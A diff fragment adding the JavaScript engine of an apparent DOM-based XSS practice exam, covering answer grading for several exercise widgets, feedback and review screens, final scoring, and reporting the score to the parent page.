+    var placed=ans.placed[i];
+    if(placed===it.bin){C++;right.push({t:it.t,why:it.why||'Correct bin.'});}
+    else if(placed!=null){W++;wrong.push({t:it.t+' (placed in "'+placed+'")',why:it.why||'Wrong bin in this scenario.'});}
+    else missed.push({t:it.t,why:it.why||'You left this item out.'});
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function gOrder(ex,ans){
+  var T=ex.widget.items.length,C=0,W=0,right=[],wrong=[],missed=[];
+  ans.seq.forEach(function(itemIdx,pos){
+    var ok=itemIdx===pos;
+    if(ok){C++;right.push({t:'Position '+(pos+1)+': '+ex.widget.items[itemIdx].t,why:(ex.widget.why&&ex.widget.why[pos])||'Correct position.'});}
+    else{W++;wrong.push({t:'Position '+(pos+1)+': '+ex.widget.items[itemIdx].t,why:(ex.widget.whyWrong&&ex.widget.whyWrong[pos])||'This item does not belong here.'});}
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function gMatch(ex,ans){
+  var T=ex.widget.left.length,C=0,W=0,right=[],wrong=[],missed=[];
+  ex.widget.left.forEach(function(L,i){
+    var sel=ans.sel[i];
+    var selTxt=sel!=null?ex.widget.right[sel].t:'(no pick)';
+    if(sel===i){C++;right.push({t:L.t+' \u2192 '+ex.widget.right[i].t,why:ex.widget.right[i].why||'Correct pair.'});}
+    else if(sel!=null){W++;wrong.push({t:L.t+' \u2192 '+selTxt,why:ex.widget.right[sel].why||'This pair does not fit.'});}
+    else missed.push({t:L.t+' \u2192 '+ex.widget.right[i].t,why:ex.widget.right[i].why||'You left this pair empty.'});
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function gFill(ex,ans){
+  var T=ex.widget.blanks.length,C=0,W=0,right=[],wrong=[],missed=[];
+  ex.widget.blanks.forEach(function(tok,i){
+    var f=ans.filled[i];
+    if(f===tok){C++;right.push({t:'Blank '+(i+1)+': '+tok,why:(ex.widget.why&&ex.widget.why[i])||'Correct word for this blank.'});}
+    else if(f){W++;wrong.push({t:'Blank '+(i+1)+': '+f,why:(ex.widget.whyWrong&&ex.widget.whyWrong[i])||'This word does not fit this blank.'});}
+    else missed.push({t:'Blank '+(i+1)+': '+tok,why:(ex.widget.why&&ex.widget.why[i])||'This blank was left empty.'});
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function gLog(ex,ans){
+  var T=0,C=0,W=0,right=[],wrong=[],missed=[];
+  ex.widget.rows.forEach(function(r,i){
+    var picked=ans.sel.indexOf(i)>=0;
+    if(r.evidence){T++;
+      if(picked){C++;right.push({t:r.shortLine||r.line,why:r.why||'Real evidence.'});}
+      else missed.push({t:r.shortLine||r.line,why:r.why||'Evidence you did not select.'});
+    } else if(picked){W++;wrong.push({t:r.shortLine||r.line,why:r.why||'Not evidence of the issue.'});}
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function normPath(p){return String(p||'').toLowerCase().replace(/^\.\//,'').replace(/\/+$/,'');}
+function cmdNorm(cmd){return String(cmd||'').replace(/\\+/g,'').toLowerCase();}
+function partMatcher(spec){
+  var v=spec.v;
+  return function(t,cmd){
+    switch(spec.m){
+      case 'tool': return !!t[0]&&t[0].toLowerCase()===v;
+      case 'flag': return t.slice(1).some(function(x){return x.toLowerCase()===v.toLowerCase();});
+      case 'flagpair':
+        return t.slice(1).some(function(x,i,arr){return (x.toLowerCase()===v&&arr[i+1]&&arr[i+1].toLowerCase()===spec.v2)||x.toLowerCase()===(v+'='+spec.v2);});
+      case 'pattern': return cmdNorm(cmd).indexOf(v.toLowerCase())>=0;
+      case 'patternall': return spec.v.every(function(s){return cmdNorm(cmd).indexOf(s.toLowerCase())>=0;});
+      case 'target': return t.slice(1).some(function(x){return normPath(x)===normPath(v);});
+      case 'contains': return cmdNorm(cmd).indexOf(v.toLowerCase())>=0;
+      case 'destunder': return t.some(function(x){return normPath(x).indexOf(normPath(v))===0;});
+      case 'regex': return new RegExp(v,spec.flags||'i').test(cmd);
+      case 'notregex': return !new RegExp(v,spec.flags||'i').test(cmd);
+      case 'or': return spec.v.some(function(s){return partMatcher({m:s.m,v:s.v,v2:s.v2,flags:s.flags})(t,cmd);});
+    }
+    return false;
+  };
+}
+function gradeTerminal(ex,cmd){
+  var w=ex.widget,t=tokenize(cmd),C=0,W=0,right=[],wrong=[],missed=[],nearMiss=[],destructive=false,destMsg='';
+  (w.destructive||[]).forEach(function(d){
+    if(new RegExp(d.re,d.flags||'i').test(cmd)){destructive=true;destMsg=d.msg;}
+  });
+  (w.parts||[]).forEach(function(p){
+    var ok=partMatcher(p)(t,cmd), bad=p.bad?partMatcher(p.bad)(t,cmd):false;
+    if(ok){C++;right.push({t:p.label,why:p.why||'Correct part.'});}
+    else if(bad){W++;wrong.push({t:p.label,why:p.whyBad||'This part of the command is wrong here.'});}
+    else missed.push({t:p.label,why:p.why||'Missing from your command.'});
+  });
+  (w.nearMiss||[]).forEach(function(n){ if(new RegExp(n.re,n.flags||'i').test(cmd)) nearMiss.push(n); });
+  var T=(w.parts||[]).length||1;
+  var earned=destructive?0:Math.floor(Math.max(0,C-W)/T*100);
+  return {earned:earned,T:T,C:C,W:W,right:right,wrong:wrong,missed:missed,
+    canonical:w.canonical,partsDoc:w.partsDoc||[],nearMiss:nearMiss,destructive:destructive,destMsg:destMsg};
+}
+function gTerminal(ex,ans){ return gradeTerminal(ex,ans.cmd); }
+
+/* ============================== feedback ============================== */
+function showFeedback(ex,res){
+  var slot=$('#fbslot');slot.innerHTML='';
+  var status,cls,ic;
+  if(res.earned>=100){status='\u2713 CORRECT';cls='fb-correct';ic='\u2713';}
+  else if(res.earned>=1){status='\u25D0 PARTIALLY CORRECT';cls='fb-partial';ic='\u25D0';}
+  else {status='\u2717 INCORRECT';cls='fb-wrong';ic='\u2717';}
+  var fb=el('div','fb '+cls);
+  fb.appendChild(el('div','fb-h',ic+' '+status));
+  var b=el('div','fb-b');
+  b.appendChild(el('p','fb-pts','Points: <strong>'+res.earned+' / 100</strong>'+(S.hintUsed[ex.id]?' (hint used: capped at 90 before partial credit, final = partial \u00D7 0.9)':'')));
+  if(res.earned>=1&&res.earned<100){
+    b.appendChild(el('p','small','Partial credit is intentional \u2014 in real cybersecurity work you often get some parts right and some wrong. The exam rewards exactly the parts you got right.'));
+  }
+  if(ex.widget.kind==='terminal') b.appendChild(termFeedback(ex,res));
+  if(res.T>1) b.appendChild(multiFeedback(ex,res));
+  else b.appendChild(singleFeedback(ex,res));
+  if(res.nearMiss&&res.nearMiss.length){
+    var nm=el('div','study');nm.innerHTML='<strong>Close calls worth studying:</strong><ul>'+
+      res.nearMiss.map(function(n){return '<li>'+esc(n.warn)+'</li>';}).join('')+'</ul>';
+    b.appendChild(nm);
+  }
+  if(res.destructive){
+    var dz=el('div','study');dz.innerHTML='<strong>'+icon('warn')+' Dangerous command:</strong> '+esc(res.destMsg||'This command would have destroyed evidence in a real incident.');
+    b.appendChild(dz);
+  }
+  b.appendChild(el('div','study','<strong>Why:</strong> '+esc(ex.explain.why)));
+  b.appendChild(el('div','study','<strong>What to study next:</strong> '+esc(ex.explain.study)));
+  fb.appendChild(b);slot.appendChild(fb);
+}
+function singleFeedback(ex,res){
+  var d=el('div');
+  var w=ex.widget;
+  var correctText='';
+  if(w.kind==='qcm'){ correctText=w.options.filter(function(o){return o.correct;}).map(function(o){return o.t;}).join(' '); }
+  else if(w.kind==='fill'){ correctText=w.blanks.join(', '); }
+  else if(w.kind==='steps'){ var ph=w.phases[0]; correctText=ph.type==='lines'?('code line '+ph.correctLines.map(function(n){return n+1;}).join(', ')):ph.options.filter(function(o){return o.correct;}).map(function(o){return o.t;}).join(' '); }
+  else { correctText='(see the explanation below)'; }
+  d.appendChild(el('p','','<strong>Correct answer:</strong> '+esc(correctText)));
+  d.appendChild(el('p','','<strong>Why:</strong> '+esc(ex.explain.why)));
+  return d;
+}
+function multiFeedback(ex,res){
+  var d=el('div');
+  d.appendChild(el('p','','You earned <strong>'+res.earned+' out of 100</strong> points on this exercise ('+res.C+' of '+res.T+' correct elements, '+res.W+' wrong pick'+(res.W===1?'':'s')+', formula: (correct \u2212 wrong) \u00F7 total).'));
+  function block(title,cls,items,emptyMsg){
+    d.appendChild(el('p','sub-h sub-'+cls+' '+cls,title));
+    if(!items.length){d.appendChild(el('p','small',emptyMsg));return;}
+    var ul=el('ul');
+    items.forEach(function(it){ ul.appendChild(el('li','','<strong>'+esc(it.t)+'</strong> \u2014 '+esc(it.why))); });
+    d.appendChild(ul);
+  }
+  block('What you got right','sub-ok',res.right,'Nothing was fully right this time.');
+  block('What you got wrong','sub-bad',res.wrong,'No wrong picks \u2014 good discipline.');
+  block('What you missed','sub-miss',res.missed,'You found every correct element.');
+  return d;
+}
+function termFeedback(ex,res){
+  var d=el('div');
+  d.appendChild(el('p','sub-h','Canonical command'));
+  var cr=el('div','copyrow');
+  var code=el('pre','mono',esc(res.canonical));
+  cr.appendChild(code);
+  var cb=el('button','copybtn','\u29C9 Copy');
+  cb.addEventListener('click',function(){
+    try{navigator.clipboard.writeText(res.canonical);}catch(e){}
+  });
+  cr.appendChild(cb);d.appendChild(cr);
+  d.appendChild(el('p','small','Part-by-part:'));
+  var ul=el('ul');
+  (res.partsDoc||[]).forEach(function(p){ul.appendChild(el('li', '', '<strong>'+esc(p.k)+'</strong> \u2014 '+esc(p.v)));});
+  d.appendChild(ul);
+  if(res.nearMiss&&res.nearMiss.length){
+    d.appendChild(el('p','small','Your command was close but had a problem:'));
+    var ul2=el('ul');res.nearMiss.forEach(function(n){ul2.appendChild(el('li','sub-miss',esc(n.warn)));});d.appendChild(ul2);
+  }
+  return d;
+}
+
+/* ============================== review skipped screen ============================== */
+function showReview(){
+  var stage=$('#stage');stage.innerHTML='';
+  var c=el('div','card');
+  c.appendChild(el('h2','','\u26A0 Review skipped exercises'));
+  if(S.skipped.length===0){
+    c.appendChild(el('p','','You have answered every exercise \u2014 nothing is left in the skipped pool.'));
+    c.appendChild(el('p','small','Press Finish to submit your exam and see your result.'));
+  } else {
+    c.appendChild(el('p','','You skipped '+S.skipped.length+' exercise'+(S.skipped.length===1?'':'s')+'. You can return to each one and answer it as many times as needed, as long as the timer has not ended.'));
+    c.appendChild(el('p','small','If you finish now, every exercise left unanswered is excluded from the score: it adds nothing to your points and nothing to the total.'));
+  }
+  var byTheme={};
+  S.order.forEach(function(id){
+    var ex=EXAM.exercises.find(function(e){return e.id===id;});
+    var t=byTheme[ex.theme]||(byTheme[ex.theme]={a:0,n:0});
+    t.n++; if(S.answered[id])t.a++;
+  });
+  c.appendChild(el('div','theme-h','Progress by theme'));
+  var chips=el('div','chips');
+  Object.keys(byTheme).forEach(function(k){
+    chips.appendChild(el('span','chip',esc(k)+': '+byTheme[k].a+'/'+byTheme[k].n+' answered'));
+  });
+  c.appendChild(chips);
+  var list=el('div');
+  if(S.returnTo){
+    var exr=EXAM.exercises.find(function(e){return e.id===S.returnTo;});
+    var rowR=el('div','card');
+    rowR.appendChild(el('p','','<strong>\u21A9 Continue where you left off:</strong> '+esc(exr.title)+' <span class="small">(you opened the review from this exercise \u2014 it is not answered yet)</span>'));
+    var bR=el('button','btn btn-warn','\u21A9 Back to this exercise');
+    bR.addEventListener('click',function(){
+      S.fromReview=false;
+      var id=S.returnTo; S.returnTo=null;
+      S.pos=S.order.indexOf(id);
+      renderExercise(id);
+    });
+    rowR.appendChild(bR);list.appendChild(rowR);
+  }
+  S.skipped.forEach(function(id){
+    var ex=EXAM.exercises.find(function(e){return e.id===id;});
+    var row=el('div','card');
+    row.appendChild(el('p','','<strong>'+esc(ex.title)+'</strong> <span class="small">('+esc(ex.theme)+')</span>'));
+    var b=el('button','btn','\u21A9 Answer this one');
+    b.addEventListener('click',function(){gotoSkipped(id);});
+    row.appendChild(b);list.appendChild(row);
+  });
+  c.appendChild(list);
+  var br=el('div','btnrow');
+  var fin=el('button','btn btn-warn','\u2713 Finish exam');
+  fin.addEventListener('click',finishExam);
+  br.appendChild(fin);c.appendChild(br);
+  stage.appendChild(c);
+  updateHeader();drawTimer();
+  window.scrollTo(0,0);
+}
+
+/* ============================== results ============================== */
+function finishExam(){
+  var idsNow=Object.keys(S.answered);
+  if(idsNow.length===0){
+    document.querySelectorAll('.pauseov').forEach(function(p){p.remove();});
+    $('#stage').classList.remove('blurred');
+    S.isAutoPausedAfterCheck=false;
+    var stage=$('#stage');stage.innerHTML='';
+    var c=el('div','card');
+    c.appendChild(el('h2','','\u26A0 Exam not submitted \u2014 nothing was answered'));
+    if(S.remaining>0){
+      c.appendChild(el('p','','The exam cannot be submitted with zero answered exercises. Answer at least one exercise first, then submit again. You still have '+fmtSec(S.remaining)+' on the timer.'));
+      var br=el('div','btnrow');
+      var back=el('button','btn','\u26A0 Open the skipped-exercise review');
+      back.addEventListener('click',function(){ S.returnTo=null; showReview(); });
+      br.appendChild(back);
+      if(S.cur&&!S.answered[S.cur.ex.id]){
+        var cont=el('button','btn btn-warn','\u25B6 Return to the current exercise');
+        cont.addEventListener('click',function(){ S.pos=S.order.indexOf(S.cur.ex.id); renderExercise(S.cur.ex.id); });
+        br.appendChild(cont);
+      }
+      c.appendChild(br);
+    } else {
+      c.appendChild(el('p','','Time is up and no exercise was answered. The exam was not scored and no result was reported to the site.'));
+      var rb=el('button','btn btn-warn','\u21BA Retake exam');
+      rb.addEventListener('click',retake);
+      c.appendChild(rb);
+    }
+    stage.appendChild(c);
+    updateHeader();drawTimer();
+    window.scrollTo(0,0);
+    return;
+  }
+  S.isRunning=false;S.isManuallyPaused=false;S.isAutoPausedAfterCheck=false;
+  document.querySelectorAll('.pauseov').forEach(function(p){p.remove();});
+  $('#stage').classList.remove('blurred');
+  var ids=Object.keys(S.answered);
+  var earned=0,possible=ids.length*100;
+  ids.forEach(function(id){earned+=S.answered[id].earned;});
+  var full=0,partial=0,wrong=0;
+  ids.forEach(function(id){var e=S.answered[id].earned; if(e>=100)full++;else if(e>=1)partial++;else wrong++;});
+  var skippedLeft=S.order.filter(function(id){return !S.answered[id];}).length;
+  var percent=possible>0?Math.round(earned/possible*100):0;
+  var passed=percent>=PASS&&possible>0;
+  var stage=$('#stage');stage.innerHTML='';
+  var c=el('div','card');
+  c.appendChild(el('h2','','\uD83C\uDFC1 Final result'));
+  var panel=passed?el('div','pass-panel'):el('div','fail-panel');
+  var pctEl=el('div','bigpct','0%');pctEl.id='final-pct';
+  panel.appendChild(el('p','','<strong>'+(passed?'\u2713 PASS \u2014 certificate of completion':'\u2717 FAIL \u2014 retake recommended')+'</strong>'));
+  panel.appendChild(pctEl);
+  panel.appendChild(el('p','','You earned <strong id="final-pts">0</strong> out of <strong>'+possible+'</strong> possible points, over '+ids.length+' answered exercise'+(ids.length===1?'':'s')+'. Passing score: '+PASS+'%.'));
+  if(passed){
+    panel.appendChild(el('p','small','This certificate-style result means you mastered the '+esc(META.severityLabel)+' tier of DOM-based XSS: '+full+' fully correct, '+partial+' partially correct, '+wrong+' incorrect.'));
+  } else {
+    panel.appendChild(el('p','small','You must retake this exam to pass. Study the report below first \u2014 it shows every gap.'));
+    var rb=el('button','btn btn-warn','\u21BA Retake exam');
+    rb.addEventListener('click',retake);
+    panel.appendChild(rb);
+  }
+  c.appendChild(panel);
+  c.appendChild(el('h2','','Breakdown'));
+  var tw=el('div','tblwrap');
+  tw.innerHTML='<table class="rpt"><tr><th>Outcome</th><th>Count</th></tr>'+
+    '<tr><td class="st-correct">\u2713 Fully correct (100 pts)</td><td>'+full+'</td></tr>'+
+    '<tr><td class="st-partial">\u25D0 Partially correct (1\u201399 pts)</td><td>'+partial+'</td></tr>'+
+    '<tr><td class="st-wrong">\u2717 Fully incorrect (0 pts)</td><td>'+wrong+'</td></tr>'+
+    '<tr><td class="st-skip">\u26A0 Skipped, never answered (excluded)</td><td>'+skippedLeft+'</td></tr>'+
+    '<tr><td><strong>Points earned / possible (answered only)</strong></td><td><strong>'+earned+' / '+possible+'</strong></td></tr></table>';
+  c.appendChild(tw);
+  /* per-theme table */
+  var themes={};
+  ids.forEach(function(id){
+    var ex=EXAM.exercises.find(function(e){return e.id===id;});
+    var t=themes[ex.theme]||(themes[ex.theme]={e:0,p:0,n:0});
+    t.e+=S.answered[id].earned;t.p+=100;t.n+=1;
+  });
+  var tt=el('div','tblwrap');var th='<table class="rpt"><tr><th>Theme</th><th>Answered</th><th>Earned</th><th>Possible</th></tr>';
+  Object.keys(themes).forEach(function(k){th+='<tr><td>'+esc(k)+'</td><td>'+themes[k].n+'</td><td>'+themes[k].e+'</td><td>'+themes[k].p+'</td></tr>';});
+  tt.innerHTML=th+'</table>';
+  c.appendChild(tt);
+  c.appendChild(el('h2','','Detailed report \u2014 every exercise'));
+  var rep=el('div');
+  S.order.forEach(function(id){
+    var ex=EXAM.exercises.find(function(e){return e.id===id;});
+    var a=S.answered[id];
+    var row=el('div','card');
+    if(!a){
+      row.appendChild(el('p','','<span class="st-skip">\u26A0 Not answered \u2014 not counted.</span> <strong>'+esc(ex.title)+'</strong>'));
+      row.appendChild(el('p','small','(Left skipped and never answered: excluded from the score. It contributed neither to your points nor to the total.)'));
+      rep.appendChild(row);return;
+    }
+    var st=a.earned>=100?'<span class="st-correct">\u2713 Correct</span>':(a.earned>=1?'<span class="st-partial">\u25D0 Partially correct</span>':'<span class="st-wrong">\u2717 Incorrect</span>');
+    row.appendChild(el('p','',st+' \u2014 <strong>'+esc(ex.title)+'</strong> \u2014 '+a.earned+'/100'+(a.hint?' (hint used)':'')));
+    row.appendChild(el('p','small','<strong>Correct elements:</strong> '+esc(correctSummary(ex))));
+    var ul=el('ul');
+    a.res.right.forEach(function(it){ul.appendChild(el('li','sub-ok','\u2713 '+esc(it.t)+' \u2014 '+esc(it.why)));});
+    a.res.wrong.forEach(function(it){ul.appendChild(el('li','sub-bad','\u2717 '+esc(it.t)+' \u2014 '+esc(it.why)));});
+    a.res.missed.forEach(function(it){ul.appendChild(el('li','sub-miss','\u25D1 '+esc(it.t)+' \u2014 '+esc(it.why)));});
+    row.appendChild(ul);
+    if(ex.widget.kind==='terminal'){
+      var cr=el('pre','mono',esc(a.res.canonical));
+      row.appendChild(cr);
+    }
+    row.appendChild(el('p','small','<strong>Why:</strong> '+esc(ex.explain.why)+' <strong>Study:</strong> '+esc(ex.explain.study)));
+    rep.appendChild(row);
+  });
+  c.appendChild(rep);
+  var rb2=el('button','btn btn-warn','\u21BA Retake exam (new shuffle)');
+  rb2.addEventListener('click',retake);
+  c.appendChild(rb2);
+  stage.appendChild(c);
+  window.scrollTo(0,0);
+  animateScore(earned,possible,percent,passed);
+}
+function correctSummary(ex){
+  var w=ex.widget,out=[];
+  if(w.kind==='qcm')out=w.options.filter(function(o){return o.correct;}).map(function(o){return o.t;});
+  else if(w.kind==='steps')w.phases.forEach(function(ph){out.push(ph.type==='lines'?('line '+ph.correctLines.map(function(n){return n+1;}).join('/')):ph.options.filter(function(o){return o.correct;}).map(function(o){return o.t;}).join(' | '));});
+  else if(w.kind==='bins')out=w.items.filter(function(i){return true;}).map(function(i){return i.t+' \u2192 '+i.bin;});
+  else if(w.kind==='order')out=w.items.map(function(i,k){return (k+1)+'. '+i.t;});
+  else if(w.kind==='match')w.left.forEach(function(L,i){out.push(L.t+' \u2192 '+w.right[i].t);});
+  else if(w.kind==='fill')out=w.blanks;
+  else if(w.kind==='logviewer')out=w.rows.filter(function(r){return r.evidence;}).map(function(r){return r.shortLine||r.line;});
+  else if(w.kind==='terminal')out=[w.canonical];
+  return out.join(' \u2022 ');
+}
+function animateScore(earned,possible,percent,passed){
+  var pe=$('#final-pts'),pc=$('#final-pct');
+  if(!pe){reportScore(earned,possible);return;}
+  var shown=0,steps=Math.max(1,Math.min(30,earned));
+  var iv=setInterval(function(){
+    shown+=Math.ceil(earned/steps);
+    if(shown>=earned){shown=earned;clearInterval(iv);
+      pe.textContent=shown+' / '+possible;pc.textContent=percent+'%';
+      reportScore(earned,possible);
+    } else { pe.textContent=shown+' / '+possible;pc.textContent=Math.round(shown/Math.max(1,possible)*100)+'%'; }
+  },40);
+}
+function reportScore(pointsEarned,pointsPossible){
+  if(S.reported)return;
+  S.reported=true;
+  var percent=pointsPossible>0?Math.round((pointsEarned/pointsPossible)*100):0;
+  try{
+    parent.postMessage({
+      type:'CYBERPULSE_SCORE',
+      topicId:META.topicId,
+      batch:META.batch,
+      score:pointsEarned,
+      total:pointsPossible,
+      percent:percent,
+      passed:percent>=PASS
+    },location.origin);
+  }catch(e){ /* Opened directly rather than inside the site. Nothing to report to. */ }
+}
+function retake(){
+  S=freshState();S.attempt++;
+  startExam();
+}
+
+/* ============================== handshake ============================== */
+var pendingUsername=null;
+window.addEventListener('message',function(event){
+  if(!event.data)return;
+  if(event.data.type!=='CYBERPULSE_INIT'&&event.data.type!=='CYBERMASTERY_INIT')return;
+  try{
+    pendingUsername=event.data.username||'';
+    if(S)S.username=pendingUsername;
+    var g=$('#greet');
+    if(g&&pendingUsername)g.textContent='Welcome, '+pendingUsername+'. '+g.textContent;
+  }catch(e){}
+});
+
+/* ============================== intro screen ============================== */
+function buildIntro(){
+  S=freshState();
+  var stage=$('#stage');stage.innerHTML='';
+  var c=el('div','card');
+  var greetTxt='Practice exam for the topic <strong>DOM-based XSS</strong>.';
+  if(S.username) greetTxt='Welcome, '+esc(S.username)+'. '+greetTxt;
+  c.appendChild(el('p','greet-line','<span id="greet">'+greetTxt+'</span>'));
+  var sev=el('div','sevbanner sev-'+META.difficulty,icon('shield')+' This tier: '+esc(META.severityLabel)+' \u2014 '+esc(META.severityBlurb));
+  c.appendChild(sev);
+  c.appendChild(el('h1','',esc(META.title)));
+  c.appendChild(el('h2','','\uD83D\uDDFA Keywords covered \u2014 concepts grouped by theme'));
+  var cc=el('div','card');
+  EXAM.concepts.forEach(function(t){
+    cc.appendChild(el('div','theme-h',esc(t.theme)));
+    var ch=el('div','chips');
+    t.items.forEach(function(i){ch.appendChild(el('span','chip',esc(i)));});
+    cc.appendChild(ch);
+  });
+  c.appendChild(cc);
+  c.appendChild(el('h2','','\uD83D\uDCD6 About DOM-based XSS (what you will learn)'));
+  EXAM.intro.forEach(function(p){ c.appendChild(el('p','',esc(p))); });
+  c.appendChild(el('h2','','\uD83D\uDCCB How this exam works'));
+  var ul=el('ul','rules');
+  EXAM.introRules.forEach(function(r){ul.appendChild(el('li','',esc(r)));});
+  c.appendChild(ul);
+  var br=el('div','btnrow');
+  var st=el('button','btn','\u25B6 Start the exam');
+  st.addEventListener('click',startExam);
+  br.appendChild(st);c.appendChild(br);
+  stage.appendChild(c);
+  $('#hdr').classList.add('hidden');
+  window.scrollTo(0,0);
+}
+function startExam(){
+  $('#hdr').classList.remove('hidden');
+  S.order=shuffle(EXAM.exercises.map(function(e){return e.id;}));
+  S.pos=0;S.answered={};S.skipped=[];S.hintUsed={};S.reported=false;
+  S.isRunning=true;S.isManuallyPaused=false;S.isAutoPausedAfterCheck=false;
+  S.remaining=META.timerSeconds;
+  buildHeader();
+  advance();
+}
+document.addEventListener('DOMContentLoaded',function(){
+  buildIntro();
+  setInterval(tick,1000);
+});
+
+</script>
+</body>
+</html>
